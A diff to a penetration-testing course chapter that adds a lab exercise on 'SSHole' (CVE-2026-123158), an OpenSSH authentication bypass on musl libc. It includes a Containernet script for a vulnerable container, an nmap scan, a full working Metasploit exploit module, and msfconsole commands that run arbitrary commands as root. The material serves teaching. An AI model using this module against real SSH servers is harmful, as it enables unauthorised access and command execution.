@@ -1,4 +1,4 @@
-<a name="exploitation-and-post-exploitation"></a>
+**<a name="exploitation-and-post-exploitation"></a>
 # Exploitation and Post Exploitation
 
 
@@ -8,6 +8,266 @@
 The Metasploit Project is an open-source project that provides a public resource for researching security vulnerabilities and developing code that allows a network administrator to hack into their own network, identify security risks, and document which vulnerabilities need to be addressed first. The Metasploit Project's best-known creation is the Metasploit Framework, which is a software platform for developing, testing, and executing exploits. It can be used to create security testing tools and exploit modules, and also as a penetration testing system.
 
 msfconsole is probably the most popular interface for the Metasploit Framework (MSF). It provides a centralized, all-in-one console and allows efficient access to virtually all options available in MSF, and can be launched with the msfconsole command. The main components of MSF are exploits, which are pieces of code written to take advantage of specific vulnerabilities, and can be active, meaning they will exploit a specific host, run to completion, and then exit, or passive, which wait for hosts and exploit them as they connect.
+
+
+<a name="sshole"></a>
+## SSHole
+
+* **Note:** This vulnerability was prepared during my class by my students, [Ivyson Lucas](https://github.com/ivysonnn) and Geraldo Lucas.
+
+ 
+SSHole (CVE-2026-123158) is a critical authentication bypass vulnerability
+affecting OpenSSH when running on systems that use musl libc (such as Alpine Linux)
+compiled without PAM (Pluggable Authentication Modules). The vulnerability stems from improper error handling within the system's `crypt()`
+function when processing overlong inputs (specifically passwords between 257 and
+1024 characters). When an input exceeds the expected length, `crypt()` encounters an
+error and incorrectly returns `*` (a disabled/invalid password hash indicator) instead
+of failing safely. You can find more about sshole [here](https://sshhole.com/).
+
+In this exercise, Metasploit will be used to gain access to Alice's shell by exploring SSHole.
+
+```python
+#!/usr/bin/python
+
+import os
+from containernet.net import Containernet
+from containernet.cli import CLI
+from containernet.term import makeTerm
+from mininet.log import info, setLogLevel
+
+def topology():
+    "Create a network."
+    DISPLAY_ID = 0
+    net = Containernet(ipBase='10.200.0.0/24')
+
+    os.system('sudo xhost +local:docker')
+    os.system('export DISPLAY=:{}'.format(DISPLAY_ID))
+
+    info("*** Creating nodes\n")
+    s1 = net.addSwitch('s1', failMode="standalone")
+    alice1 = net.addDocker('alice', dimage="ivysonnn/sshhole", cpu_shares=20,
+                           volumes=['/tmp/.X11-unix:/tmp/.X11-unix:rw'],
+                           environment={'DISPLAY':":{}".format(DISPLAY_ID)}, 
+                           mac='00:00:00:00:00:01')
+    chuck1 = net.addDocker('chuck', dimage="ramonfontes/seguranca", cpu_shares=20,
+                         volumes=['/tmp/.X11-unix:/tmp/.X11-unix:rw'],
+                         environment={'DISPLAY':":{}".format(DISPLAY_ID)}, 
+                         mac='00:00:00:00:00:02')
+
+    info("*** Creating Links\n")
+    net.addLink(s1, alice1)
+    net.addLink(s1, chuck1)
+
+    info("*** Starting network\n")
+    net.build()
+    s1.start([])
+
+    alice1.cmd("echo '10.200.0.1 alice' > /etc/hosts && /usr/sbin/sshd -D -e &")
+    alice1.cmd("echo 'bob i love you' > /love_letter.txt")
+    makeTerm(chuck1, cmd="bash")
+
+    info("*** Running CLI\n")
+    CLI(net)
+
+    info("*** Stopping network\n")
+    net.stop()
+
+
+if __name__ == '__main__':
+    setLogLevel('info')
+    topology()
+```
+
+Running the code above launches Alpine Linux with a vulnerable version of OpenSSH on Alice.
+
+Then, scan the SSH service from the Chuck's terminal.
+
+```
+chuck# nmap -sV -p 22 10.200.0.1
+```
+
+We confirm that Alice is running OpenSSH 10.6 and that's possibly a vulnerable version.
+This is because version 10.6 has two distinct releases: 10.6p1(vulnerable) and 10.6p2(fixed).
+
+```ruby
+# This module requires Metasploit: https://metasploit.com/download
+# Current source: https://github.com/rapid7/metasploit-framework
+
+require 'net/ssh'
+require 'stringio'
+
+class FakeTerminal < StringIO
+  def noecho
+    yield self
+  end
+  def echo=(val); end
+  def raw; yield self; end
+  def tty?; true; end
+end
+
+class MetasploitModule < Msf::Exploit::Remote
+  Rank = ExcellentRanking
+
+  include Msf::Exploit::Remote::Tcp
+  include Msf::Auxiliary::Report
+
+  def initialize(info = {})
+    super(
+      update_info(
+        info,
+        'Name'           => 'OpenSSH *SSHole Authentication Bypass Exploit (CVE-2026-123158)',
+        'Description'    => %q{
+          This module exploits CVE-2026-123158 (*SSHole), an authentication bypass
+          vulnerability in OpenSSH running on musl libc (e.g., Alpine Linux) without PAM,
+          caused by incorrect error handling in crypt() for overlong inputs.
+          It bypasses authentication via sequential overlong password attempts in the same
+          TCP session and executes a custom command retrieved from the datastore.
+        },
+        'Author'         => [
+          'Ivyson Lucas <ivysonlucas27@hotmail.com>',
+          'Geraldo Lucas <geraldolucas10@gmail.com>'
+        ],
+        'License'        => MSF_LICENSE,
+        'References'     => [
+          ['CVE',  '2026-123158'],
+          ['URL',  'https://sshhole.com']
+        ],
+        'DisclosureDate' => '2026-11-05',
+        'Targets'        => [
+          [ 'Alpine Linux / Musl Libc Target', { 'Platform' => %w[unix linux], 'Arch' => ARCH_CMD } ]
+        ],
+        'DefaultAction'  => 'Command'
+      )
+    )
+
+    register_options([
+      Opt::RPORT(22),
+      OptString.new('USERNAME',     [true, 'Target username to exploit', 'root']),
+      OptString.new('CMD',          [true, 'Command to execute on the target', 'id && uname -a']),
+      OptInt.new('PASSWORD_LEN',    [true, 'Length of overlong password to send', 300]),
+      OptFloat.new('TIMEOUT',       [true, 'SSH connection timeout in seconds', 10])
+    ])
+  end
+
+  def open(host, port, _connection_options = nil)
+    Rex::Socket::Tcp.create(
+      'PeerHost' => host,
+      'PeerPort' => port,
+      'Proxies'  => datastore['Proxies'],
+      'Context'  => { 'Msf' => framework, 'MsfExploit' => self }
+    )
+  end
+
+  def exploit
+    ip          = datastore['RHOSTS']
+    username    = datastore['USERNAME']
+    pass_length = datastore['PASSWORD_LEN']
+    timeout     = datastore['TIMEOUT']
+    port        = datastore['RPORT']
+    target_cmd  = datastore['CMD']
+
+    unless pass_length.between?(257, 1024)
+      fail_with(Failure::BadConfig, "PASSWORD_LEN must be between 257 and 1024 (got #{pass_length})")
+    end
+
+    overlong_pass = 'A' * pass_length
+
+    print_status("#{ip}:#{port} - Attempting CVE-2026-123158 authentication bypass for user '#{username}'...")
+
+    ssh = nil
+    begin
+      orig_stdin = $stdin
+      $stdin = FakeTerminal.new("#{overlong_pass}\n#{overlong_pass}\n")
+
+      ssh = Net::SSH.start(
+        ip,
+        username,
+        password:                   overlong_pass,
+        port:                       port,
+        timeout:                    timeout,
+        auth_methods:               ['password'],
+        number_of_password_prompts: 2,
+        verify_host_key:            :never,
+        proxy:                      self
+      )
+
+    rescue Net::SSH::AuthenticationFailed
+      fail_with(Failure::NoAccess, "#{ip}:#{port} - Authentication failed / Target not vulnerable.")
+    rescue Net::SSH::ConnectionTimeout, Errno::ECONNREFUSED, Errno::ETIMEDOUT => e
+      fail_with(Failure::Unreachable, "#{ip}:#{port} - Connection error: #{e.message}")
+    rescue StandardError => e
+      fail_with(Failure::Unknown, "#{ip}:#{port} - Unexpected error: #{e.class} #{e.message}")
+    ensure
+      $stdin = orig_stdin if defined?(orig_stdin)
+    end
+
+    if ssh
+      print_good("#{ip}:#{port} - EXPLOIT SUCCESSFUL! Authentication bypassed for '#{username}' (CVE-2026-123158)")
+
+      report_vuln(
+        host:        ip,
+        port:        port,
+        proto:       'tcp',
+        name:        'CVE-2026-123158 *SSHole OpenSSH Authentication Bypass',
+        info:        "Successfully bypassed authentication as '#{username}' using a #{pass_length}-char password.",
+        refs:        references
+      )
+
+      print_status("#{ip}:#{port} - Executing command from datastore: '#{target_cmd}'...")
+
+      ssh.open_channel do |channel|
+        channel.exec("#{target_cmd}\n") do |ch, success|
+          unless success
+            print_error("Could not execute command channel.")
+            return
+          end
+
+          ch.on_data do |c, data|
+            print data
+            $stdout.flush
+          end
+
+          ch.on_extended_data do |c, type, data|
+            print data
+            $stdout.flush
+          end
+        end
+      end
+
+      ssh.loop
+    else
+      fail_with(Failure::NotVulnerable, "#{ip}:#{port} - Target not vulnerable.")
+    end
+  end
+end
+```
+Copy the script above, create a file as `sshhole.rb`, and paste it inside.
+
+```
+chuck# nano sshhole.rb
+
+chuck# cp sshhole.rb opt/metasploit-framework/embedded/framework/modules/exploits/linux/ssh/
+
+
+```
+
+Then, we start msfconsole and configure the exploit:
+
+```
+chuck# msfconsole
+chuck-msf > use exploits/linux/ssh/sshhole
+chuck-msf exploit(linux/ssh/sshhole) > set RHOSTS 10.200.0.1
+chuck-msf exploit(linux/ssh/sshhole) > set USERNAME root
+chuck-msf exploit(linux/ssh/sshhole) > set CMD cat /love_letter.txt
+chuck-msf exploit(linux/ssh/sshhole) > exploit
+```
+
+If all goes right it will print `bob i love you`.
+
+The CMD option accepts any Linux command you would like to run.
+
+Keep in mind that once Chuck authenticates, his working directory is /home/alice, so consider this path when running different commands.
+
 
 <a name="backdoors"></a>
 ## Backdoors
@@ -162,7 +422,6 @@ chuck-msf  exploit(unreal_ircd_3281_backdoor) > exploit
 From this point on, just as with the Telnet example on port 21, where you could access Alice's files, here you can also view files in the same way by issuing Linux commands.
 
 More details about the vulnerability found in UnreaIRCD can be found at https://www.cvedetails.com/cve/CVE-2010-2075/.
-
 
 
 <a name="extracting-database-information"></a>
